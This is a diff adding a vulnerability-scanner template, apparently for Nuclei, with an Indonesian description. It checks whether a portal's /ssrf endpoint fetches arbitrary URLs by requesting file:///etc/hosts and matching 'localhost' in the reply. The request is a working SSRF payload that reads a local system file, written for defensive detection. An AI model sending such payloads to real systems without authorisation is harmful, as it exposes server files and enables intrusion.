@@ -1,0 +1,20 @@
+id: portal-ssrf-file-scheme
+info:
+  name: SSRF via file:// scheme on /ssrf
+  author: randedet.co
+  severity: high
+  description: |
+    Endpoint /ssrf mem-fetch URL arbitrer tanpa pembatasan skema, mengizinkan pembacaan file lokal via file://.
+  tags: ssrf,file-scheme,portal,custom
+  classification:
+    cwe-id: CWE-918
+  reference:
+    - https://owasp.org/www-community/attacks/Server_Side_Request_Forgery
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/ssrf?url=file:///etc/hosts"
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200 && contains(body, "localhost")'
